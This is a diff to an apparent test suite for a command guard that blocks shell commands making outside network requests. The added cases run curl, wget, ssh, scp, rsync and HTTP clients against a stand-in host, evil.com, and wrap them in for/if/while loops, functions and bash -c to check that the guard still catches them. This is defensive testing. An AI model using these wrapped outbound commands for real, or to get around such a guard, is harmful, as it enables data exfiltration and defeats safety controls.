@@ -90,6 +90,8 @@ const cases: CheckCase[] = [
 	allow("curl -x http://127.0.0.1:8080 http://localhost", "loopback proxy"),
 	allow("wget -U agent --header 'X-A: example.com' http://localhost/"),
 	allow("grep curl README.md", "the word curl as an argument"),
+	allow("echo do curl http://evil.com", "do as an argument"),
+	allow("grep -r then curl.txt", "then as an argument"),
 	allow("grep -rn wget docs/x.md", "the word wget after options"),
 	allow("git grep curl", "git subcommand argument"),
 	block("sudo -u root curl https://example.com", "wrapper with option value"),
@@ -196,7 +198,54 @@ const cases: CheckCase[] = [
 	allow("sftp localhost:/upload", "sftp path"),
 ];
 
-runCheckCases(cases, (command) => checkCommand(command, cwd));
+const clientInvocations = [
+	{ client: "curl", external: "curl http://evil.com", loopback: "curl http://localhost:3000" },
+	{ client: "wget", external: "wget http://evil.com", loopback: "wget http://localhost:3000" },
+	{ client: "http", external: "http http://evil.com", loopback: "http http://localhost:3000" },
+	{ client: "https", external: "https http://evil.com", loopback: "https http://localhost:3000" },
+	{ client: "xh", external: "xh http://evil.com", loopback: "xh http://localhost:3000" },
+	{ client: "xhs", external: "xhs http://evil.com", loopback: "xhs http://localhost:3000" },
+	{ client: "ssh", external: "ssh evil.com ls", loopback: "ssh localhost ls" },
+	{ client: "scp", external: "scp f evil.com:/tmp/f", loopback: "scp f localhost:/tmp/f" },
+	{ client: "sftp", external: "sftp evil.com", loopback: "sftp localhost" },
+	{ client: "rsync", external: "rsync -a src/ evil.com:dst/", loopback: "rsync -a src/ localhost:dst/" },
+] as const;
+
+const shellForms: readonly ((command: string) => string)[] = [
+	(command) => `for p in 1; do ${command}; done`,
+	(command) => `if true; then ${command}; fi`,
+	(command) => `if ${command}; then ls; fi`,
+	(command) => `while true; do ${command}; done`,
+	(command) => `while ${command}; do ls; done`,
+	(command) => `until ${command}; do ls; done`,
+	(command) => `if a; then b; else ${command}; fi`,
+	(command) => `if a; then b; elif ${command}; then c; fi`,
+	(command) => `{ ${command}; }`,
+	(command) => `! ${command}`,
+	(command) => `f() { ${command}; }`,
+];
+
+const scriptForms = [
+	{ name: "one line", run: (command: string) => command },
+	{ name: "multi-line", run: (command: string) => command.replaceAll("; ", ";\n") },
+	{ name: "bash -c", run: (command: string) => `bash -c ${JSON.stringify(command)}` },
+] as const;
+
+const keywordCases: CheckCase[] = [];
+const disabledKeywordCommands: string[] = [];
+for (const invocation of clientInvocations) {
+	for (const shellForm of shellForms) {
+		for (const scriptForm of scriptForms) {
+			const external = scriptForm.run(shellForm(invocation.external));
+			const loopback = scriptForm.run(shellForm(invocation.loopback));
+			keywordCases.push(block(external, `${invocation.client} in a keyword command position, ${scriptForm.name}`));
+			keywordCases.push(allow(loopback, `${invocation.client} loopback in a keyword command position, ${scriptForm.name}`));
+			disabledKeywordCommands.push(external);
+		}
+	}
+}
+
+runCheckCases([...cases, ...keywordCases], (command) => checkCommand(command, cwd));
 
 // Opt-out: with the guard disabled external requests pass, while the GitHub
 // API destructive-request check still applies.
@@ -216,6 +265,9 @@ for (const command of [
 	'ssh "$HOST"',
 ]) {
 	check(`disabled: ${command} allowed`, run(command), false);
+}
+for (const command of disabledKeywordCommands) {
+	check(`disabled: keyword form allowed: ${command}`, checkCommand(command, cwd, 0, cwd, disabled).dangerous, false);
 }
 check("disabled: HTTPie GitHub DELETE still blocked", run("http DELETE https://api.github.com/repos/o/r"), true);
 check("enabled: HTTPie GitHub DELETE blocked", checkCommand("http DELETE https://api.github.com/repos/o/r", cwd).dangerous, true);
